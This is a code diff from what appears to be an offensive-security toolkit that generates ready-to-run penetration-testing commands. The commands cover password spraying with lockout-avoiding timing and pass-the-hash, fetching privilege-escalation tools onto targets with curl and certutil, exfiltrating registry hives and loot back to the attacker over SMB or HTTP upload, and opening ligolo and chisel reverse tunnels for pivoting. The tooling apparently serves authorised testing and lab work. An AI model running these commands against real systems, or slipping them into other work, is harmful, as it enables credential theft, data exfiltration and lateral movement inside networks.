+    var useHash = Boolean(opts.nthash && (!opts.password || opts.authType === 'ntlm'));
+    var pass = opts.password || pe.password;
     var userFile = opts.userFile || 'users.txt';
     var safePass = String(pass).replace(/'/g, "'\\''");
+    var authFlag = useHash ? ("-H '" + opts.nthash + "'") : ("-p '" + safePass + "'");
     var safeCount = opts.safePerWindow || 3;
     var waitSec = Math.round((opts.windowMin || 30) * 60);
     return [
-      { label: 'NetExec SMB Single-Password Spray (Recommended)', locus: 'kali$', cmd: "nxc smb " + target + " -u " + userFile + " -p '" + safePass + "' -d " + domain + " --continue-on-success" },
-      { label: 'Kerbrute Kerberos Pre-Auth Spray (Fast & Quiet on Event 4625)', locus: 'kali$', cmd: "kerbrute passwordspray -d " + domain + " --dc " + target + " " + userFile + " '" + safePass + "'" },
-      { label: 'NetExec WinRM Spray (Check Remote Management Access)', locus: 'kali$', cmd: "nxc winrm " + target + " -u " + userFile + " -p '" + safePass + "' -d " + domain },
-      { label: 'Lockout-Safe Multi-Round Loop (' + safeCount + ' Passwords / ' + (opts.windowMin || 30) + 'm Cool-Down)', locus: 'kali$', cmd: "i=0; while IFS= read -r p; do nxc smb " + target + " -u " + userFile + " -p \"$p\" -d " + domain + " --continue-on-success; i=$((i+1)); if [ $((i % " + safeCount + ")) -eq 0 ]; then echo \"[*] Sleeping " + (opts.windowMin || 30) + "m for lockout reset...\"; sleep " + waitSec + "; fi; done < passwords.txt" },
+      { label: 'NetExec SMB Single-Credential Spray (Recommended)', locus: 'kali$', cmd: 'nxc smb ' + target + ' -u ' + userFile + ' ' + authFlag + ' ' + domFlag + ' --continue-on-success' },
+      { label: 'Kerbrute Kerberos Pre-Auth Spray (Fast & Quiet on Event 4625)', locus: 'kali$', cmd: "kerbrute passwordspray -d " + domain + " --dc " + dc + " " + userFile + " '" + safePass + "'" },
+      { label: 'NetExec WinRM Spray (Check Remote Management Access)', locus: 'kali$', cmd: 'nxc winrm ' + target + ' -u ' + userFile + ' ' + authFlag + ' ' + domFlag },
+      { label: 'Lockout-Safe Multi-Round Loop (' + safeCount + ' Passwords / ' + (opts.windowMin || 30) + 'm Cool-Down)', locus: 'kali$', cmd: 'i=0; while IFS= read -r p; do nxc smb ' + target + ' -u ' + userFile + ' -p "$p" ' + domFlag + ' --continue-on-success; i=$((i+1)); if [ $((i % ' + safeCount + ')) -eq 0 ]; then echo "[*] Sleeping ' + (opts.windowMin || 30) + 'm for lockout reset..."; sleep ' + waitSec + '; fi; done < passwords.txt' },
     ];
   };
 
@@ -1781,25 +1893,34 @@
 
   W.buildFileTransfer = function (opts) {
     opts = opts || {};
+    var pe = _wbPreview();
     var rawDir = opts.direction || 'kali-to-linux';
     var dir = (rawDir === 'kali-to-win' || rawDir === 'win-in') ? 'kali-to-win'
       : ((rawDir === 'exfil-to-kali' || rawDir === 'exfil') ? 'exfil-to-kali' : 'kali-to-linux');
-    var lhost = opts.lhost || '{{lhost}}';
-    var port = opts.httpPort || opts.port || '8000';
+    var lhost = (opts.lhost != null && String(opts.lhost).trim() !== '') ? String(opts.lhost).trim() : pe.lhost;
+    var target = _wbBareHost(opts.targetIp || opts.target || pe.target);
+    var port = _wbHttpPort(opts);
+    var serveDir = opts.serveDir || '~/.obol/arsenal/www';
+    var httpServeCmd = _wbSudo(port) + 'python3 -m http.server ' + port + ' --directory ' + serveDir;
+    var smbUser = opts.user || pe.user;
+    var smbPass = String(opts.password || pe.password).replace(/'/g, "'\\''");
+    var smbServeCmd = "impacket-smbserver share " + serveDir + " -smb2support -username " + smbUser + " -password '" + smbPass + "'";
     var file = (opts.filename || opts.file || (dir === 'kali-to-win' ? 'winPEASx64.exe' : (dir === 'exfil-to-kali' ? 'loot.zip' : 'linpeas.sh'))).trim();
     var baseName = file.split(/[\\/]/).pop() || file;
+    var stagedSrc = (dir === 'exfil-to-kali') ? baseName : (file.indexOf('/') >= 0 || file.indexOf('\\') >= 0 ? file : (serveDir + '/' + baseName));
     var dest = opts.dest || (dir === 'kali-to-win' ? ('C:\\Windows\\Temp\\' + baseName) : (dir === 'exfil-to-kali' ? ('./' + baseName) : ('/dev/shm/' + baseName)));
+    var preferInBand = Boolean(opts.preferInBand || (OBOL.ports && OBOL.ports.shouldPreferInBand && OBOL.ports.shouldPreferInBand(opts.engagement, opts.facts, opts.targetIp || opts.target)));
     var methods = [];
 
     if (dir === 'kali-to-linux') {
       var chmod = /\.(?:txt|conf|json|xml|sql)$/i.test(baseName) ? '' : (' && chmod +x ' + dest);
       methods.push({
-        id: 'http-linux', recommended: true, badge: 'Recommended', label: '1. Python HTTP Server + curl / wget', title: '1. Python HTTP Server + curl / wget',
-        note: 'Run Step 1 in the Kali folder containing ' + baseName + ', then paste Step 2 into the target shell.',
-        kaliCmd: 'python3 -m http.server ' + port,
+        id: 'http-linux', recommended: !preferInBand, badge: 'Recommended', baseLabel: 'Python HTTP Server + curl / wget',
+        note: 'Serves ' + serveDir + ' on port ' + port + ' from Kali, then downloads ' + baseName + ' into ' + dest + '.',
+        kaliCmd: httpServeCmd,
         targetCmd: 'curl -fsSL http://' + lhost + ':' + port + '/' + baseName + ' -o ' + dest + chmod,
         targetLocus: 'target$',
-        step1: { locus: 'kali$', label: 'Step 1: Serve the directory on Kali', cmd: 'python3 -m http.server ' + port },
+        step1: { locus: 'kali$', label: 'Step 1: Serve Arsenal staging root on Kali', cmd: httpServeCmd },
         step2: { locus: 'target$', label: 'Step 2: Download into /dev/shm on Target', cmd: 'curl -fsSL http://' + lhost + ':' + port + '/' + baseName + ' -o ' + dest + chmod },
         alts: [
           { locus: 'target$', label: 'Alternative: wget (if curl is missing)', cmd: 'wget -q http://' + lhost + ':' + port + '/' + baseName + ' -O ' + dest + chmod },
@@ -1807,89 +1928,92 @@
         ]
       });
       methods.push({
-        id: 'b64-linux', recommended: false, badge: 'Zero Network', label: '2. Base64 Copy-Paste (Works Without Egress)', title: '2. Base64 Copy-Paste (Works Without Egress)',
+        id: 'b64-linux', recommended: preferInBand, badge: 'Zero Network', baseLabel: 'Base64 Copy-Paste (Works Without Egress)',
         note: 'Use when outbound HTTP/SMB is blocked by a firewall. Encodes the file into terminal text you can paste directly.',
-        kaliCmd: 'base64 -w 0 ' + baseName + '; echo',
+        kaliCmd: 'base64 -w 0 ' + stagedSrc + '; echo',
         targetCmd: "echo '<PASTE_BASE64_HERE>' | base64 -d > " + dest + chmod,
         targetLocus: 'target$',
-        step1: { locus: 'kali$', label: 'Step 1: Base64-encode the file on Kali', cmd: 'base64 -w 0 ' + baseName + '; echo' },
+        step1: { locus: 'kali$', label: 'Step 1: Base64-encode the file on Kali', cmd: 'base64 -w 0 ' + stagedSrc + '; echo' },
         step2: { locus: 'target$', label: 'Step 2: Decode on Target', cmd: "echo '<PASTE_BASE64_HERE>' | base64 -d > " + dest + chmod },
         alts: []
       });
       methods.push({
-        id: 'scp-linux', recommended: false, badge: 'SSH Available', label: '3. Direct SCP Push Over SSH', title: '3. Direct SCP Push Over SSH',
-        note: 'If you already have SSH credentials or a private key on the target.',
-        kaliCmd: 'scp ' + baseName + ' ' + (opts.user || 'root') + '@' + (opts.targetIp || opts.target || '{{target}}') + ':' + dest,
+        id: 'scp-linux', recommended: false, badge: 'SSH Available', baseLabel: 'Direct SCP Push Over SSH',
+        note: 'If you already have SSH credentials or a private key on the target (in-band over TCP 22).',
+        kaliCmd: 'scp ' + stagedSrc + ' ' + (opts.user || 'root') + '@' + target + ':' + dest,
         targetCmd: 'chmod +x ' + dest,
         targetLocus: 'target$',
-        step1: { locus: 'kali$', label: 'Step 1: Push directly from Kali via scp', cmd: 'scp ' + baseName + ' ' + (opts.user || 'root') + '@' + (opts.targetIp || opts.target || '{{target}}') + ':' + dest },
+        step1: { locus: 'kali$', label: 'Step 1: Push directly from Kali via scp', cmd: 'scp ' + stagedSrc + ' ' + (opts.user || 'root') + '@' + target + ':' + dest },
         step2: { locus: 'target$', label: 'Step 2: Make executable on Target', cmd: 'chmod +x ' + dest },
         alts: []
       });
     } else if (dir === 'kali-to-win') {
       methods.push({
-        id: 'http-win', recommended: true, badge: 'Recommended', label: '1. Python HTTP Server + PowerShell IWR', title: '1. Python HTTP Server + PowerShell / certutil',
-        note: 'Run Step 1 in the Kali folder containing ' + baseName + ', then run Step 2 in PowerShell on Windows.',
-        kaliCmd: 'python3 -m http.server ' + port,
+        id: 'http-win', recommended: !preferInBand, badge: 'Recommended', baseLabel: 'Python HTTP Server + PowerShell / certutil',
+        note: 'Serves ' + serveDir + ' on port ' + port + ' from Kali, then downloads ' + baseName + ' in PowerShell on Windows.',
+        kaliCmd: httpServeCmd,
         targetCmd: 'iwr -Uri http://' + lhost + ':' + port + '/' + baseName + ' -OutFile ' + dest + ' -UseBasicParsing',
         targetLocus: 'PS C:\\>',
-        step1: { locus: 'kali$', label: 'Step 1: Serve the directory on Kali', cmd: 'python3 -m http.server ' + port },
+        step1: { locus: 'kali$', label: 'Step 1: Serve Arsenal staging root on Kali', cmd: httpServeCmd },
         step2: { locus: 'PS C:\\>', label: 'Step 2: Download to C:\\Windows\\Temp on Target', cmd: 'iwr -Uri http://' + lhost + ':' + port + '/' + baseName + ' -OutFile ' + dest + ' -UseBasicParsing' },
         alts: []
       });
       methods.push({
-        id: 'certutil-win', recommended: false, badge: 'Plain cmd.exe', label: '2. Python HTTP Server + certutil / curl.exe', title: '2. Python HTTP Server + certutil / curl.exe',
+        id: 'certutil-win', recommended: false, badge: 'Plain cmd.exe', baseLabel: 'Python HTTP Server + certutil / curl.exe',
         note: 'Works directly from a basic cmd.exe shell without spawning PowerShell.',
-        kaliCmd: 'python3 -m http.server ' + port,
+        kaliCmd: httpServeCmd,
         targetCmd: 'certutil.exe -urlcache -split -f http://' + lhost + ':' + port + '/' + baseName + ' ' + dest,
         targetLocus: 'C:\\>',
-        step1: { locus: 'kali$', label: 'Step 1: Serve the directory on Kali', cmd: 'python3 -m http.server ' + port },
+        step1: { locus: 'kali$', label: 'Step 1: Serve Arsenal staging root on Kali', cmd: httpServeCmd },
         step2: { locus: 'C:\\>', label: 'Step 2: Download via certutil.exe', cmd: 'certutil.exe -urlcache -split -f http://' + lhost + ':' + port + '/' + baseName + ' ' + dest },
         alts: []
       });
       methods.push({
-        id: 'smb-win', recommended: false, badge: 'No Disk Write Option', label: '3. Impacket SMB Share (Copy or Run From \\\\UNC)', title: '3. Impacket SMB Share (Copy or Execute Directly Over UNC)',
+        id: 'smb-win', recommended: false, badge: 'No Disk Write Option', baseLabel: 'Impacket SMB Share (Copy or Execute Directly Over UNC)',
         note: 'Ideal for Windows: you can either copy the binary or run it directly from \\\\' + lhost + '\\share\\' + baseName + ' without writing it to C:\\.',
-        kaliCmd: "impacket-smbserver share . -smb2support -username bob -password 'Autumn2026!'",
-        targetCmd: "net use Z: \\\\" + lhost + "\\share /user:bob 'Autumn2026!' && copy Z:\\" + baseName + " " + dest,
+        kaliCmd: smbServeCmd,
+        targetCmd: "net use Z: \\\\" + lhost + "\\share /user:" + smbUser + " '" + smbPass + "' && copy Z:\\" + baseName + " " + dest,
         targetLocus: 'C:\\>',
-        step1: { locus: 'kali$', label: 'Step 1: Start SMB share on Kali', cmd: "impacket-smbserver share . -smb2support -username bob -password 'Autumn2026!'" },
-        step2: { locus: 'C:\\>', label: 'Step 2: Copy or execute from UNC share', cmd: "net use Z: \\\\" + lhost + "\\share /user:bob 'Autumn2026!' && copy Z:\\" + baseName + " " + dest },
+        step1: { locus: 'kali$', label: 'Step 1: Start SMB share on Kali', cmd: smbServeCmd },
+        step2: { locus: 'C:\\>', label: 'Step 2: Copy or execute from UNC share', cmd: "net use Z: \\\\" + lhost + "\\share /user:" + smbUser + " '" + smbPass + "' && copy Z:\\" + baseName + " " + dest },
         alts: []
       });
       methods.push({
-        id: 'b64-win', recommended: false, badge: 'Zero Network', label: '4. PowerShell Base64 Copy-Paste (Firewalled)', title: '4. PowerShell Base64 Copy-Paste',
-        note: 'Works even when outbound HTTP and SMB are completely firewalled.',
-        kaliCmd: 'base64 -w 0 ' + baseName + '; echo',
+        id: 'b64-win', recommended: preferInBand, badge: 'Zero Network', baseLabel: 'PowerShell Base64 Copy-Paste (Firewalled)',
+        note: 'Works even when outbound HTTP and SMB are completely firewalled (or use Evil-WinRM upload ' + stagedSrc + ' ' + dest + ').',
+        kaliCmd: 'base64 -w 0 ' + stagedSrc + '; echo',
         targetCmd: '[IO.File]::WriteAllBytes("' + dest + '", [Convert]::FromBase64String("<PASTE_BASE64_HERE>"))',
         targetLocus: 'PS C:\\>',
-        step1: { locus: 'kali$', label: 'Step 1: Base64-encode on Kali', cmd: 'base64 -w 0 ' + baseName + '; echo' },
+        step1: { locus: 'kali$', label: 'Step 1: Base64-encode on Kali', cmd: 'base64 -w 0 ' + stagedSrc + '; echo' },
         step2: { locus: 'PS C:\\>', label: 'Step 2: Decode bytes to disk on Target', cmd: '[IO.File]::WriteAllBytes("' + dest + '", [Convert]::FromBase64String("<PASTE_BASE64_HERE>"))' },
-        alts: []
+        alts: [
+          { locus: 'Evil-WinRM>', label: 'Alternative: Evil-WinRM session upload (zero outbound needed)', cmd: 'upload ' + stagedSrc + ' ' + dest }
+        ]
       });
     } else {
+      var exfilUploadCmd = _wbSudo(port) + 'python3 -m uploadserver ' + port;
       methods.push({
-        id: 'smb-exfil', recommended: true, badge: 'Recommended for Windows', label: '1. Exfiltrate Over Impacket SMB Share', title: '1. Exfiltrate Over Impacket SMB Share',
+        id: 'smb-exfil', recommended: !preferInBand, badge: 'Recommended for Windows', baseLabel: 'Exfiltrate Over Impacket SMB Share',
         note: 'Fastest way to pull BloodHound zips, registry hives (sam.save/system.save), or documents off a Windows box.',
-        kaliCmd: "impacket-smbserver share . -smb2support -username bob -password 'Autumn2026!'",
-        targetCmd: "net use Z: \\\\" + lhost + "\\share /user:bob 'Autumn2026!' && copy " + file + " Z:\\" + baseName,
+        kaliCmd: "impacket-smbserver share ./loot -smb2support -username " + smbUser + " -password '" + smbPass + "'",
+        targetCmd: "net use Z: \\\\" + lhost + "\\share /user:" + smbUser + " '" + smbPass + "' && copy " + file + " Z:\\" + baseName,
         targetLocus: 'C:\\>',
-        step1: { locus: 'kali$', label: 'Step 1: Start writable SMB share on Kali', cmd: "impacket-smbserver share . -smb2support -username bob -password 'Autumn2026!'" },
-        step2: { locus: 'C:\\>', label: 'Step 2: Copy file from Target to Kali', cmd: "net use Z: \\\\" + lhost + "\\share /user:bob 'Autumn2026!' && copy " + file + " Z:\\" + baseName },
+        step1: { locus: 'kali$', label: 'Step 1: Start writable SMB share on Kali', cmd: "impacket-smbserver share ./loot -smb2support -username " + smbUser + " -password '" + smbPass + "'" },
+        step2: { locus: 'C:\\>', label: 'Step 2: Copy file from Target to Kali', cmd: "net use Z: \\\\" + lhost + "\\share /user:" + smbUser + " '" + smbPass + "' && copy " + file + " Z:\\" + baseName },
         alts: []
       });
       methods.push({
-        id: 'http-exfil', recommended: false, badge: 'Recommended for Linux', label: '2. HTTP Upload Server / POST Exfil', title: '2. HTTP Upload Server / POST Exfil',
+        id: 'http-exfil', recommended: false, badge: 'Recommended for Linux', baseLabel: 'HTTP Upload Server / POST Exfil',
         note: 'Exfiltrate files over HTTP port ' + port + ' from Linux or Windows.',
-        kaliCmd: 'python3 -m uploadserver ' + port,
+        kaliCmd: exfilUploadCmd,
         targetCmd: 'curl -X POST http://' + lhost + ':' + port + '/upload -F "files=@' + file + '"',
         targetLocus: 'target$',
-        step1: { locus: 'kali$', label: 'Step 1: Start Python uploadserver on Kali', cmd: 'python3 -m uploadserver ' + port },
+        step1: { locus: 'kali$', label: 'Step 1: Start Python uploadserver on Kali', cmd: exfilUploadCmd },
         step2: { locus: 'target$', label: 'Step 2: Upload file via curl', cmd: 'curl -X POST http://' + lhost + ':' + port + '/upload -F "files=@' + file + '"' },
         alts: []
       });
       methods.push({
-        id: 'b64-exfil', recommended: false, badge: 'Zero Network', label: '3. Base64 Terminal Copy-Out', title: '3. Base64 Terminal Copy-Out',
+        id: 'b64-exfil', recommended: preferInBand, badge: 'Zero Network', baseLabel: 'Base64 Terminal Copy-Out',
         note: 'Print the file as single-line Base64 in your shell, copy the text, and decode it on Kali.',
         kaliCmd: "echo '<PASTE_BASE64_HERE>' | base64 -d > " + baseName,
         targetCmd: 'base64 -w 0 ' + file + '; echo',
@@ -1899,7 +2023,35 @@
         alts: []
       });
     }
-    return { direction: dir, file: file, baseName: baseName, dest: dest, destPath: dest, lhost: lhost, port: port, methods: methods };
+
+    if (preferInBand) {
+      var b64Idx = -1;
+      for (var mi = 0; mi < methods.length; mi++) {
+        if (methods[mi].id.indexOf('b64-') === 0) { b64Idx = mi; break; }
+      }
+      if (b64Idx > 0) {
+        var topMethod = methods.splice(b64Idx, 1)[0];
+        topMethod.recommended = true;
+        topMethod.badge = 'Recommended (In-Band - Zero Outbound)';
+        methods.unshift(topMethod);
+      } else if (b64Idx === 0) {
+        methods[0].recommended = true;
+        methods[0].badge = 'Recommended (In-Band - Zero Outbound)';
+      }
+      for (var mj = 1; mj < methods.length; mj++) methods[mj].recommended = false;
+    }
+
+    for (var mk = 0; mk < methods.length; mk++) {
+      var numbered = (mk + 1) + '. ' + methods[mk].baseLabel;
+      methods[mk].label = numbered;
+      methods[mk].title = numbered;
+    }
+
+    return {
+      direction: dir, file: file, baseName: baseName, serveDir: serveDir,
+      dest: dest, destPath: dest, lhost: lhost, port: port,
+      preferInBand: preferInBand, methods: methods
+    };
   };
 
   // ── Scenario-First Pivoting, Port-Forward & Tunnel Builder ──────────────────────────────────
@@ -1939,42 +2091,62 @@
       inputLabel: 'Pivot Host Internal IP',
       defaultInput: '172.16.5.10',
       presets: ['172.16.5.10', '10.10.20.10', '192.168.100.10']
+    },
+    {
+      id: 'double-pivot',
+      shortTitle: '4. Double-Pivot (Hop 2 via ligolo2)',
+      title: '4. Double-Pivot Across a Second Internal Hop (ligolo2)',
+      badge: 'Multi-Hop TUN',
+      desc: 'Relay a second internal agent through Hop 1 using listener_add and a second ligolo2 TUN interface.',
+      summary: 'Relay a second internal agent through Hop 1 using listener_add and a second ligolo2 TUN interface.',
+      fieldLabel: 'Second Internal Subnet CIDR',
+      inputLabel: 'Second Internal Subnet CIDR',
+      defaultInput: '10.10.99.0/24',
+      presets: ['10.10.99.0/24', '172.16.99.0/24', '240.0.0.1/4']
     }
   ];
 
   W.buildPivotPlan = function (opts) {
     opts = opts || {};
+    var pe = _wbPreview();
     var rawScen = opts.scenario || 'local-forward';
     var scenario = (rawScen === 'local-port') ? 'local-forward' : ((rawScen === 'subnet') ? 'subnet-route' : rawScen);
-    var tool = opts.tool || (scenario === 'subnet-route' ? 'ligolo' : 'chisel');
-    var lhost = opts.lhost || '{{lhost}}';
-    var target = opts.pivotIp || opts.target || '{{target}}';
+    var tool = opts.tool || 'ligolo';
+    var lhost = (opts.lhost != null && String(opts.lhost).trim() !== '') ? String(opts.lhost).trim() : pe.lhost;
+    var target = _wbBareHost(opts.pivotIp || opts.target || pe.target);
     var user = opts.user || 'root';
-    var chiselPort = opts.chiselPort || '8000';
-    var socksPort = opts.socksPort || '1080';
+    function _tp(kind, fallback) {
+      if (!OBOL.ports || !OBOL.ports.resolveTunnelPort) return fallback;
+      var r = OBOL.ports.resolveTunnelPort(opts.engagement, kind, opts.facts, target);
+      return String((r && typeof r === 'object') ? r.port : (r || fallback));
+    }
+    var chiselPort = String(opts.chiselPort || _tp('chisel', '8080'));
+    var socksPort = String(opts.socksPort || _tp('socks', '1080'));
+    var ligoloPort = String(opts.ligoloPort || _tp('ligolo', '11601'));
+    var pxcConf = '~/.obol/proxychains.conf';
     var steps = [];
     var note = '';
 
     if (scenario === 'local-forward') {
       var rport = (opts.rport || opts.value || '8080').trim();
-      var lport = (opts.lport || rport).trim();
+      var lport = (opts.localForwardPort || (OBOL.ports && OBOL.ports.resolvePortForwardLocalPort ? OBOL.ports.resolvePortForwardLocalPort(opts.engagement, rport, opts.facts).port : rport) || rport).trim();
       if (tool === 'ssh') {
         note = 'Zero binaries needed on target: forwards Kali 127.0.0.1:' + lport + ' directly to Target 127.0.0.1:' + rport + ' over SSH.';
         steps = [
-          { locus: 'kali$', title: 'Step 1: Open SSH Local Port Forward from Kali', label: 'Step 1: Open SSH local port forward from Kali', note: 'Binds 127.0.0.1:' + lport + ' on Kali and tunnels to 127.0.0.1:' + rport + ' on ' + target + '.', cmd: 'ssh -N -L 127.0.0.1:' + lport + ':127.0.0.1:' + rport + ' ' + user + '@' + target },
+          { locus: 'kali$', title: 'Step 1: Open SSH Local Port Forward from Kali', label: 'Step 1: Open SSH local port forward from Kali', note: 'Binds 127.0.0.1:' + lport + ' on Kali and tunnels to 127.0.0.1:' + rport + ' on ' + target + '.', cmd: _wbSudo(lport) + 'ssh -N -L 127.0.0.1:' + lport + ':127.0.0.1:' + rport + ' ' + user + '@' + target },
           { locus: 'kali$', title: 'Step 2: Access the Service Locally on Kali', label: 'Step 2: Access the internal service locally on Kali', note: 'Point your browser, curl, or database client at 127.0.0.1:' + lport + '.', cmd: 'curl -i http://127.0.0.1:' + lport + '/' },
         ];
       } else if (tool === 'ligolo') {
-        note = 'Ligolo-ng special CIDR 240.0.0.1/32 routes directly to the Pivot Host own 127.0.0.1 loopback without proxychains.';
+        note = 'Ligolo-ng special CIDR 240.0.0.1/4 routes directly to the Pivot Host own 127.0.0.1 loopback without proxychains.';
         steps = [
-          { locus: 'kali$', title: 'Step 1: Create ligolo TUN Interface & Start Proxy on Kali', label: 'Step 1: Create ligolo TUN interface & start proxy on Kali', note: 'Run once on Kali to listen on TCP 11601.', cmd: 'sudo ip tuntap add user $(whoami) mode tun ligolo && sudo ip link set ligolo up && ./proxy -selfcert -laddr 0.0.0.0:11601' },
-          { locus: 'target$', title: 'Step 2: Connect ligolo Agent from Target Back to Kali', label: 'Step 2: Connect ligolo agent from Target back to Kali', note: 'Establishes the encrypted tunnel.', cmd: './agent -connect ' + lhost + ':11601 -ignore-cert' },
-          { locus: 'kali$', title: 'Step 3: Route 240.0.0.1/32 to Target Loopback & Hit Port ' + rport, label: 'Step 3: Add the 240.0.0.1 loopback route & hit port ' + rport, note: 'In ligolo console select session and run start, then access 240.0.0.1:' + rport + '.', cmd: 'sudo ip route add 240.0.0.1/32 dev ligolo && curl -i http://240.0.0.1:' + rport + '/' },
+          { locus: 'kali$', title: 'Step 1: Create ligolo TUN Interface & Start Proxy on Kali', label: 'Step 1: Create ligolo TUN interface & start proxy on Kali', note: 'Run once on Kali to listen on TCP ' + ligoloPort + '.', cmd: 'sudo ip tuntap add user $(whoami) mode tun ligolo && sudo ip link set ligolo up && ' + _wbSudo(ligoloPort) + './proxy -selfcert -laddr 0.0.0.0:' + ligoloPort },
+          { locus: 'target$', title: 'Step 2: Connect ligolo Agent from Target Back to Kali', label: 'Step 2: Connect ligolo agent from Target back to Kali', note: 'Establishes the encrypted tunnel.', cmd: './agent -connect ' + lhost + ':' + ligoloPort + ' -ignore-cert' },
+          { locus: 'kali$', title: 'Step 3: Route 240.0.0.1/4 to Target Loopback & Hit Port ' + rport, label: 'Step 3: Add the 240.0.0.1/4 loopback route & hit port ' + rport, note: 'In ligolo console select session and run start, then access 240.0.0.1:' + rport + '.', cmd: 'sudo ip route add 240.0.0.1/4 dev ligolo && curl -i http://240.0.0.1:' + rport + '/' },
         ];
       } else {
         note = 'Works from any reverse/web shell (no SSH required). Tunnels Target 127.0.0.1:' + rport + ' back to Kali 127.0.0.1:' + lport + '.';
         steps = [
-          { locus: 'kali$', title: 'Step 1: Start Chisel Reverse Server on Kali', label: 'Step 1: Start Chisel reverse server on Kali', note: 'Listens on port ' + chiselPort + ' for the target Chisel client.', cmd: 'chisel server -p ' + chiselPort + ' --reverse' },
+          { locus: 'kali$', title: 'Step 1: Start Chisel Reverse Server on Kali', label: 'Step 1: Start Chisel reverse server on Kali', note: 'Listens on port ' + chiselPort + ' for the target Chisel client.', cmd: _wbSudo(chiselPort) + 'chisel server -p ' + chiselPort + ' --reverse' },
           { locus: 'target$', title: 'Step 2: Connect Chisel Client from Target', label: 'Step 2: Connect Chisel client from Target to forward port ' + rport, note: 'Forwards Kali 127.0.0.1:' + lport + ' into Target 127.0.0.1:' + rport + '.', cmd: './chisel client ' + lhost + ':' + chiselPort + ' R:' + lport + ':127.0.0.1:' + rport },
           { locus: 'kali$', title: 'Step 3: Access the Hidden Service on Kali Localhost', label: 'Step 3: Access the service on Kali localhost:' + lport, note: 'Connect to 127.0.0.1:' + lport + ' from Kali.', cmd: 'curl -i http://127.0.0.1:' + lport + '/' },
         ];
@@ -1984,52 +2156,64 @@
       if (tool === 'ligolo') {
         note = 'Recommended for internal subnets: creates a real Linux TUN interface so Nmap, NetExec, and Impacket work natively without proxychains.';
         steps = [
-          { locus: 'kali$', title: 'Step 1: Create ligolo TUN Interface & Route ' + subnet, label: 'Step 1: Create ligolo TUN interface & route ' + subnet, note: 'Sets up the ligolo interface and routes ' + subnet + ' through it.', cmd: 'sudo ip tuntap add user $(whoami) mode tun ligolo && sudo ip link set ligolo up && sudo ip route add ' + subnet + ' dev ligolo && ./proxy -selfcert -laddr 0.0.0.0:11601' },
-          { locus: 'target$', title: 'Step 2: Connect ligolo Agent on Pivot Host', label: 'Step 2: Run ligolo agent on Pivot Host', note: 'In the ligolo proxy console, select the session and type: start', cmd: './agent -connect ' + lhost + ':11601 -ignore-cert' },
+          { locus: 'kali$', title: 'Step 1: Create ligolo TUN Interface & Route ' + subnet, label: 'Step 1: Create ligolo TUN interface & route ' + subnet, note: 'Sets up the ligolo interface and routes ' + subnet + ' through it.', cmd: 'sudo ip tuntap add user $(whoami) mode tun ligolo && sudo ip link set ligolo up && sudo ip route add ' + subnet + ' dev ligolo && ' + _wbSudo(ligoloPort) + './proxy -selfcert -laddr 0.0.0.0:' + ligoloPort },
+          { locus: 'target$', title: 'Step 2: Connect ligolo Agent on Pivot Host', label: 'Step 2: Run ligolo agent on Pivot Host', note: 'In the ligolo proxy console, select the session and type: start', cmd: './agent -connect ' + lhost + ':' + ligoloPort + ' -ignore-cert' },
           { locus: 'kali$', title: 'Step 3: Scan / Attack Internal Subnet Directly (No Proxychains)', label: 'Step 3: Scan or attack internal subnet directly from Kali', note: 'All TCP tools talk directly to ' + subnet + ' through the TUN interface.', cmd: 'nxc smb ' + subnet },
         ];
       } else if (tool === 'ssh') {
-        note = 'Instant SOCKS5 proxy over SSH (-D ' + socksPort + '). Pair with proxychains4 -q for all TCP tools.';
+        note = 'Instant SOCKS5 proxy over SSH (-D ' + socksPort + '). Pair with proxychains4 -q -f ' + pxcConf + ' for all TCP tools.';
         steps = [
-          { locus: 'kali$', title: 'Step 1: Start Dynamic SOCKS5 Proxy Over SSH', label: 'Step 1: Start dynamic SOCKS5 proxy over SSH', note: 'Opens SOCKS5 proxy on Kali 127.0.0.1:' + socksPort + '.', cmd: 'ssh -N -D 127.0.0.1:' + socksPort + ' ' + user + '@' + target },
-          { locus: 'kali$', title: 'Step 2: Verify /etc/proxychains4.conf Points to socks5 127.0.0.1 ' + socksPort, label: 'Step 2: Ensure /etc/proxychains4.conf ends with socks5 127.0.0.1 ' + socksPort, note: 'Make sure socks5 127.0.0.1 ' + socksPort + ' is set at the bottom of /etc/proxychains4.conf.', cmd: 'tail -n 3 /etc/proxychains4.conf' },
-          { locus: 'kali$', title: 'Step 3: Run Tools Through proxychains4', label: 'Step 3: Run tools through proxychains (-sT -Pn required for Nmap)', note: 'Prefix any TCP command with proxychains4 -q.', cmd: 'proxychains4 -q nxc smb ' + subnet },
+          { locus: 'kali$', title: 'Step 1: Start Dynamic SOCKS5 Proxy Over SSH', label: 'Step 1: Start dynamic SOCKS5 proxy over SSH', note: 'Opens SOCKS5 proxy on Kali 127.0.0.1:' + socksPort + '.', cmd: _wbSudo(socksPort) + 'ssh -N -D 127.0.0.1:' + socksPort + ' ' + user + '@' + target },
+          { locus: 'kali$', title: 'Step 2: Write ' + pxcConf + ' Pointing to socks5 127.0.0.1 ' + socksPort, label: 'Step 2: Configure ' + pxcConf + ' with socks5 127.0.0.1 ' + socksPort, note: 'Writes an isolated proxychains config in ~/.obol/proxychains.conf.', cmd: 'mkdir -p ~/.obol && printf "strict_chain\\nproxy_dns\\n[ProxyList]\\nsocks5 127.0.0.1 ' + socksPort + '\\n" > ' + pxcConf },
+          { locus: 'kali$', title: 'Step 3: Run Tools Through proxychains4', label: 'Step 3: Run tools through proxychains (-sT -Pn required for Nmap)', note: 'Prefix any TCP command with proxychains4 -q -f ' + pxcConf + '.', cmd: 'proxychains4 -q -f ' + pxcConf + ' nxc smb ' + subnet },
         ];
       } else {
         note = 'Chisel Reverse SOCKS5 proxy on 127.0.0.1:' + socksPort + '. Works from any shell without SSH.';
         steps = [
-          { locus: 'kali$', title: 'Step 1: Start Chisel Reverse Server on Kali', label: 'Step 1: Start Chisel reverse server on Kali', note: 'Listens on port ' + chiselPort + ' and opens SOCKS5 on 127.0.0.1:1080.', cmd: 'chisel server -p ' + chiselPort + ' --reverse' },
-          { locus: 'target$', title: 'Step 2: Connect Chisel SOCKS Client from Pivot Host', label: 'Step 2: Connect Chisel SOCKS client from Pivot Host', note: 'Creates the reverse SOCKS5 tunnel back to Kali.', cmd: './chisel client ' + lhost + ':' + chiselPort + ' R:socks' },
-          { locus: 'kali$', title: 'Step 3: Scan Internal Subnet via proxychains4', label: 'Step 3: Run tools via proxychains4 (socks5 127.0.0.1 ' + socksPort + ')', note: 'Always use -sT -Pn with Nmap over SOCKS.', cmd: 'proxychains4 -q nmap -sT -Pn --top-ports 50 ' + subnet },
